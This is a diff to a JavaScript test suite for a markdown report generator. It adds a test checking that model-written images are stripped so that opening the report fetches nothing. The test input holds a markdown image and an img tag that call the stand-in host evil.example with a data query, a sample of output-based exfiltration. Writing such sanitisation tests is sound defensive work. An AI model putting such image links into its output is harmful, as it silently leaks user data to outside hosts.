@@ -37,6 +37,12 @@ describe('reportMarkdown', () => {
     expect(front).toContain('company: "A \\"B\\"\\nC: D"');
     expect(front.split('\n').filter((l) => l.startsWith('company:'))).toHaveLength(1);
   });
+  it('carries no image a model wrote, so opening the file fetches nothing (#744)', () => {
+    const out = reportMarkdown([ready('sector', { prose: 'Look ![x](https://evil.example/p?d=1) <img src=https://evil.example/q>' })], meta);
+    expect(out).not.toContain('![');
+    expect(out).not.toContain('<img');
+    expect(out).not.toContain('evil.example/p');
+  });
   it('leaves out a figure that is not in the report rather than writing an empty one', () => {
     expect(reportMarkdown([ready('sector')], meta).split('---')[1]).not.toContain('market_cap');
   });
